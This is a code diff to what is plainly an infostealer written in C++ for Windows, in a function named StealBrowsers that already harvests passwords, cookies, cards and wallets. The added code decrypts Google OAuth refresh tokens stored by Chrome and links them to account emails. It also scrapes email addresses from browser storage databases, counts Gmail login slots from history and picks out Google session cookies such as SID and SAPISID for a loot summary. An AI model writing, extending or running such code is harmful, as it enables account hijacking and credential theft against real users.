@@ -10,6 +10,7 @@
 #include <fstream>
 #include <algorithm>
 #include <ctime>
+#include <map>
 
 namespace fs = std::filesystem;
 
@@ -334,9 +335,10 @@ static bool DecVal(const std::vector<uint8_t>& blob, const Keys& k, std::string&
     out.clear();
     bool v10b = blob.size() >= 3 && blob[0] == 'v' && blob[1] == '1' && blob[2] == '0';
     bool v20b = blob.size() >= 3 && blob[0] == 'v' && blob[1] == '2' && blob[2] == '0';
-    if (v10b && k.has10 && AesGcmDecrypt(k.v10, blob, out) && !out.empty()) return true;
-    if (v20b && k.has20 && AesGcmDecrypt(k.v20, blob, out) && !out.empty()) return true;
-    if (!v10b && !v20b && DpapiDecryptBlob(blob, out) && !out.empty()) return true;
+    bool vx = v10b || v20b;
+    if (!vx && DpapiDecryptBlob(blob, out) && !out.empty()) return true;
+    if (vx && k.has10 && AesGcmDecrypt(k.v10, blob, out) && !out.empty()) return true;
+    if (vx && k.has20 && AesGcmDecrypt(k.v20, blob, out) && !out.empty()) return true;
     return false;
 }
 
@@ -555,6 +557,352 @@ static void ExtractAutofill(const std::string& profile, const std::vector<DWORD>
     }
 }
 
+static void LoadGoogleEmailMap(const std::string& profile,
+                                std::map<std::string, std::string>& m) {
+    m.clear();
+    std::string f = profile + "\\Preferences";
+    if (!HasFile(f)) return;
+    std::ifstream in(f, std::ios::binary);
+    if (!in) return;
+    std::string body((std::istreambuf_iterator<char>(in)), std::istreambuf_iterator<char>());
+    if (body.empty() || body.size() > 8 * 1024 * 1024) return;
+    J root;
+    if (!JParse(body, root)) return;
+    const J* arr = JGet(root, "account_info");
+    if (!arr || arr->t != 5) return;
+    for (auto& e : arr->a) {
+        if (e.t != 6) continue;
+        const J* je = JGet(e, "email");
+        std::string email = (je && je->t == 4) ? Clean(je->s) : std::string();
+        if (email.empty()) continue;
+        const J* ja = JGet(e, "account_id");
+        const J* jg = JGet(e, "gaia");
+        if (ja && ja->t == 4 && !ja->s.empty()) m[Clean(ja->s)] = email;
+        if (jg && jg->t == 4 && !jg->s.empty()) m[Clean(jg->s)] = email;
+        // account_id numerico a veces viene como numero en JSON viejo
+        if (ja && ja->t == 3) m[std::to_string((long long)ja->n)] = email;
+        if (jg && jg->t == 3) m[std::to_string((long long)jg->n)] = email;
+    }
+}
+
+static void ExtractGoogleTokens(const std::string& profile, const Keys& k,
+                                 const std::string& bname,
+                                 const std::vector<DWORD>& pids,
+                                 std::string& out, long& n) {
+    std::string db = profile + "\\Web Data";
+    if (!HasFile(db)) return;
+    MiniDb d;
+    if (!OpenDb(db, pids, d)) return;
+    std::vector<std::string> all;
+    if (!d.columns("token_service", all)) return;
+    std::string cSvc, cAcc, cTok;
+    for (auto& c : all) {
+        std::string l = Lower(c);
+        if (l == "service" && cSvc.empty()) cSvc = c;
+        else if (l == "account_id" && cAcc.empty()) cAcc = c;
+        else if ((l == "refresh_token" || l == "token" || l == "refresh_token_encrypted"
+                  || l == "encrypted_token" || l == "token_encrypted")
+                 && cTok.empty())
+            cTok = c;
+    }
+    if (cTok.empty()) return;
+    std::vector<std::string> sel;
+    int pSvc = -1, pAcc = -1, pTok = -1;
+    if (!cSvc.empty()) {
+        pSvc = (int)sel.size();
+        sel.push_back(cSvc);
+    }
+    if (!cAcc.empty()) {
+        pAcc = (int)sel.size();
+        sel.push_back(cAcc);
+    }
+    pTok = (int)sel.size();
+    sel.push_back(cTok);
+    std::vector<std::vector<Cell>> rows;
+    if (!d.select("token_service", sel, rows)) return;
+
+    std::map<std::string, std::string> emails;
+    LoadGoogleEmailMap(profile, emails);
+
+    std::string profName;
+    try {
+        profName = fs::path(profile).filename().string();
+    } catch (...) {
+        profName.clear();
+    }
+    if (profName.empty()) profName = "Default";
+    std::string tag = "[" + bname + ":" + profName + "] ";
+
+    for (auto& r : rows) {
+        std::string svc = (pSvc >= 0) ? Clean(CellText(r[pSvc])) : "";
+        std::string acc = (pAcc >= 0) ? Clean(CellText(r[pAcc])) : "";
+        // Esquema nuevo (Chrome 2024+): sin columna account_id, el id va en
+        // service="AccountId-<gaia>". Derivarlo para mapear email.
+        if (acc.empty() && svc.rfind("AccountId-", 0) == 0)
+            acc = svc.substr(10);
+        std::vector<uint8_t> enc = CellBlob(r[pTok]);
+        if (enc.empty()) continue;
+        std::string tok;
+        if (!DecVal(enc, k, tok)) continue;
+        tok = Clean(tok);
+        if (tok.size() < 10) continue;
+        if (!TextSafe(tok)) continue;
+        if (svc.empty()) svc = "-";
+        if (acc.empty()) acc = "-";
+        auto it = emails.find(acc);
+        std::string accOut = (it != emails.end()) ? (it->second + " [" + acc + "]") : acc;
+        // dedup por token (misma cuenta en varios perfiles)
+        if (!out.empty() && out.find(tok) != std::string::npos) continue;
+        out += tag + svc + " | " + accOut + " | " + tok + "\n";
+        n++;
+        if (n >= 500) break;
+    }
+}
+
+static bool IsEmailChar(char c) {
+    return (c >= 'A' && c <= 'Z') || (c >= 'a' && c <= 'z') ||
+           (c >= '0' && c <= '9') || c == '.' || c == '_' || c == '%' ||
+           c == '+' || c == '-';
+}
+
+// Emails en binario leveldb: gmail/googlemail directos, otros dominios solo
+// con 'google'/'gmail'/'account' a ±200 bytes (evita basura de extensiones).
+static void ScanEmailsInText(const std::string& c, const std::string& src,
+                              std::map<std::string, std::string>& found,
+                              bool anyDomain) {
+    size_t n = c.size();
+    for (size_t i = 0; i < n; i++) {
+        if (c[i] != '@' || i == 0 || i + 3 >= n) continue;
+        size_t a = i;
+        while (a > 0 && IsEmailChar(c[a - 1]) && (i - a) < 65) a--;
+        if (a >= i) continue;
+        size_t b = i + 1;
+        while (b < n && (IsEmailChar(c[b]) || c[b] == '.') && (b - i) < 256) b++;
+        while (b > i + 1 && c[b - 1] == '.') b--;
+        std::string dom = c.substr(i + 1, b - (i + 1));
+        size_t dot = dom.rfind('.');
+        if (dot == std::string::npos || dom.size() - dot < 3) continue;
+        if (c[a] == '.' || c[a] == '-' || c[a] == '_') continue;
+        // TLD: solo letras, 2-24 (mata "661224658.7998" y binario)
+        std::string tld = dom.substr(dot + 1);
+        if (tld.size() < 2 || tld.size() > 24) continue;
+        bool tldOk = true;
+        for (char tc : tld) {
+            if (!((tc >= 'A' && tc <= 'Z') || (tc >= 'a' && tc <= 'z'))) {
+                tldOk = false;
+                break;
+            }
+        }
+        if (!tldOk) continue;
+        std::string email = c.substr(a, b - a);
+        if (email.size() > 254) continue;
+        std::string key = Lower(email);
+        if (found.count(key)) continue;
+        std::string dl = Lower(dom);
+        bool gmail = (dl == "gmail.com" || dl == "googlemail.com");
+        // DBs compartidas (Local/Session Storage mezclan todos los origenes):
+        // solo gmail. Los directorios IndexedDB ya van acotados por origen
+        // google (anyDomain), ahi vale cualquier dominio (Workspace propios).
+        if (!gmail && !anyDomain) continue;
+        if (found.size() >= 200) return;
+        found[key] = src;
+    }
+}
+
+static void ScanGoogleLevelDb(const std::string& dir, const std::vector<DWORD>& pids,
+                               std::map<std::string, std::string>& found,
+                               const std::string& src, uint64_t& budget,
+                               bool anyDomain = false) {
+    std::error_code ec;
+    fs::directory_iterator it(dir, ec);
+    if (ec) return;
+    for (auto& e : it) {
+        if (found.size() >= 200 || budget == 0) return;
+        std::error_code ec2;
+        if (!e.is_regular_file(ec2) || ec2) continue;
+        std::string ext = Lower(e.path().extension().string());
+        if (ext != ".ldb" && ext != ".log") continue;
+        std::error_code ec3;
+        auto sz = fs::file_size(e.path(), ec3);
+        if (ec3 || sz == 0 || sz > 16 * 1024 * 1024) continue;
+        if ((uint64_t)sz > budget) continue;
+        std::string c;
+        bool have = false;
+        {
+            std::ifstream f(e.path(), std::ios::binary);
+            if (f) {
+                c.assign((std::istreambuf_iterator<char>(f)),
+                         std::istreambuf_iterator<char>());
+                have = !c.empty();
+            }
+        }
+        if (!have && !pids.empty()) {
+            std::vector<uint8_t> buf;
+            if (ReadLockedFile(pids, e.path().string(), buf) && !buf.empty()) {
+                c.assign(buf.begin(), buf.end());
+                have = true;
+            }
+        }
+        if (!have) continue;
+        budget -= (uint64_t)c.size();
+        ScanEmailsInText(c, src, found, anyDomain);
+    }
+}
+
+// Sesiones Google a nivel sitio (multi-login Gmail): emails en leveldb +
+// slots mail.google.com/mail/u/N en History + account_info de Sync.
+static void ExtractGoogleSessions(const std::string& profile, const std::string& bname,
+                                   const std::vector<DWORD>& pids,
+                                   std::string& out, long& nAcc) {
+    std::map<std::string, std::string> found;
+    uint64_t budget = 64 * 1024 * 1024;
+    ScanGoogleLevelDb(profile + "\\Local Storage\\leveldb", pids, found, "localstorage",
+                       budget);
+    ScanGoogleLevelDb(profile + "\\Session Storage", pids, found, "session", budget);
+    // IndexedDB de Google (mail/accounts/drive/docs): mismo formato leveldb.
+    {
+        const char* kGoogleIdb[] = {
+            "https_mail.google.com",      "https_accounts.google.com",
+            "https_drive.google.com",     "https_docs.google.com",
+            "https_calendar.google.com",  "https_photos.google.com",
+            "https_contacts.google.com",  "https_myaccount.google.com",
+            "https_www.google.com",
+        };
+        std::string idb = profile + "\\IndexedDB";
+        std::error_code ecIdb;
+        fs::directory_iterator itIdb(idb, ecIdb);
+        if (!ecIdb) {
+            for (auto& e : itIdb) {
+                if (found.size() >= 200 || budget == 0) break;
+                std::error_code ec2;
+                if (!e.is_directory(ec2) || ec2) continue;
+                std::string dn = Lower(e.path().filename().string());
+                bool want = false;
+                for (auto g : kGoogleIdb) {
+                    if (dn.rfind(g, 0) == 0) {
+                        want = true;
+                        break;
+                    }
+                }
+                if (!want) continue;
+                std::error_code ec3;
+                fs::directory_iterator itLv(e.path(), ec3);
+                if (ec3) continue;
+                for (auto& lv : itLv) {
+                    std::error_code ec4;
+                    if (!lv.is_directory(ec4) || ec4) continue;
+                    std::string lvn = Lower(lv.path().filename().string());
+                    if (lvn.size() < 18
+                        || lvn.compare(lvn.size() - 18, 18, ".indexeddb.leveldb") != 0)
+                        continue;
+                    ScanGoogleLevelDb(lv.path().string(), pids, found, "indexeddb",
+                                       budget, true);
+                }
+            }
+        }
+    }
+
+    std::string profName;
+    try {
+        profName = fs::path(profile).filename().string();
+    } catch (...) {
+        profName.clear();
+    }
+    if (profName.empty()) profName = "Default";
+    std::string tag = "[" + bname + ":" + profName + "] ";
+
+    // Sync (si existe) primero
+    std::map<std::string, std::string> sync;
+    LoadGoogleEmailMap(profile, sync);
+    for (auto& kv : sync) {
+        if (out.find(kv.second) != std::string::npos) continue;
+        out += tag + kv.second + " [sync:" + kv.first + "]\n";
+        nAcc++;
+    }
+    for (auto& kv : found) {
+        if (!out.empty() && out.find(kv.first) != std::string::npos) continue;
+        out += tag + kv.first + " [" + kv.second + "]\n";
+        nAcc++;
+        if (nAcc >= 200) break;
+    }
+
+    // Slots multi-login: max N en mail.google.com/mail/u/N
+    std::string db = profile + "\\History";
+    if (HasFile(db)) {
+        MiniDb d;
+        if (OpenDb(db, pids, d)) {
+            std::vector<std::vector<Cell>> rows;
+            if (d.select("urls", {"url"}, rows)) {
+                int mx = -1;
+                for (auto& r : rows) {
+                    const std::string& u = r[0].t;
+                    if (r[0].k != 3) continue;
+                    size_t q = 0;
+                    while ((q = u.find("/mail/u/", q)) != std::string::npos) {
+                        size_t s = q + 8;
+                        int v = 0;
+                        bool any = false;
+                        while (s < u.size() && u[s] >= '0' && u[s] <= '9') {
+                            v = v * 10 + (u[s] - '0');
+                            any = true;
+                            s++;
+                        }
+                        if (any && v >= 0 && v < 32 && v > mx) mx = v;
+                        q = s;
+                    }
+                }
+                if (mx >= 0)
+                    out += tag + "gmail_slots=" + std::to_string(mx + 1)
+                         + " (mail.google.com/u/0..u/" + std::to_string(mx) + ")\n";
+            }
+        }
+    }
+}
+
+// Subset de cookies ya extraidas: solo hosts google + flags de sesion.
+static void BuildGoogleCookies(BrowserData& it) {
+    it.google_cookies.clear();
+    it.google_ckflags.clear();
+    it.ngoogle_ck = 0;
+    bool sid = false, hsid = false, ssid = false, sapisid = false, apisid = false;
+    size_t p = 0;
+    while (p < it.cookies.size()) {
+        size_t eol = it.cookies.find('\n', p);
+        std::string ln = it.cookies.substr(p, (eol == std::string::npos) ? eol : eol - p);
+        bool emit = false;
+        if (!ln.empty() && ln[0] != '#') {
+            std::string body = ln;
+            const char* kH = "#HttpOnly_";
+            if (body.rfind(kH, 0) == 0) body = body.substr(10);
+            size_t t1 = body.find('\t');
+            std::string host = (t1 == std::string::npos) ? body : body.substr(0, t1);
+            if (Lower(host).find("google") != std::string::npos) {
+                emit = true;
+                it.ngoogle_ck++;
+                size_t last = body.rfind('\t');
+                if (last != std::string::npos && last > 0) {
+                    size_t prev = body.rfind('\t', last - 1);
+                    std::string nm = (prev == std::string::npos)
+                                         ? ""
+                                         : body.substr(prev + 1, last - prev - 1);
+                    if (nm == "SID") sid = true;
+                    else if (nm == "HSID") hsid = true;
+                    else if (nm == "SSID") ssid = true;
+                    else if (nm == "SAPISID") sapisid = true;
+                    else if (nm == "APISID") apisid = true;
+                }
+            }
+        }
+        if (emit) it.google_cookies += ln + "\n";
+        if (eol == std::string::npos) break;
+        p = eol + 1;
+    }
+    it.google_ckflags = std::string("SID=") + (sid ? "1" : "0") + " HSID="
+                      + (hsid ? "1" : "0") + " SSID=" + (ssid ? "1" : "0")
+                      + " SAPISID=" + (sapisid ? "1" : "0") + " APISID="
+                      + (apisid ? "1" : "0");
+}
+
 struct HistRow {
     std::string url;
     std::string title;
@@ -741,11 +1089,18 @@ BrowserOut StealBrowsers() {
             n0 = 0;
             ExtractAutofill(prof, pids, it.autofill, n0);
             it.nauto += n0;
+            n0 = 0;
+            ExtractGoogleTokens(prof, k, bname, pids, it.google_oauth, n0);
+            it.ngoogle += n0;
+            n0 = 0;
+            ExtractGoogleSessions(prof, bname, pids, it.google_accounts, n0);
+            it.ngoogle_acc += n0;
             ExtractWallets(prof, bname, wfiles);
             touched = true;
         }
         if (touched) {
             it.wallets = std::move(wfiles);
+            BuildGoogleCookies(it);
             o.npw += it.npw;
             o.nck += it.nck;
             o.ncard += it.ncard;
@@ -754,6 +1109,9 @@ BrowserOut StealBrowsers() {
             o.ndl += it.ndl;
             o.nbm += it.nbm;
             o.nauto += it.nauto;
+            o.ngoogle += it.ngoogle;
+            o.ngoogle_acc += it.ngoogle_acc;
+            o.ngoogle_ck += it.ngoogle_ck;
             o.items.push_back(std::move(it));
         }
     }
@@ -766,11 +1124,15 @@ BrowserOut StealBrowsers() {
     std::string r = "\xF0\x9F\x8C\x90" "Browsers" "\xF0\x9F\x8C\x90" "\n";
     for (auto& s : o.items) {
         r += "  \xE2\x80\xA2" " " + s.name + ": " + std::to_string(s.npw) + " passwords, "
-           + std::to_string(s.nck) + " cookies, " + std::to_string(s.ncard) + " cards\n";
+           + std::to_string(s.nck) + " cookies, " + std::to_string(s.ncard) + " cards, "
+           + std::to_string(s.ngoogle) + " oauth, " + std::to_string(s.ngoogle_acc)
+           + " gacc, " + std::to_string(s.ngoogle_ck) + " gck [" + s.google_ckflags + "]\n";
     }
     r += "  \xE2\x80\xA2" " Totals: " + std::to_string(o.nbrowsers) + " browsers, "
        + std::to_string(o.npw) + " passwords, " + std::to_string(o.nck) + " cookies, "
-       + std::to_string(o.ncard) + " cards, " + std::to_string(o.nhist) + " history";
+       + std::to_string(o.ncard) + " cards, " + std::to_string(o.nhist) + " history, "
+       + std::to_string(o.ngoogle) + " oauth, " + std::to_string(o.ngoogle_acc)
+       + " gacc, " + std::to_string(o.ngoogle_ck) + " gck";
     o.summary = r;
     return o;
 }
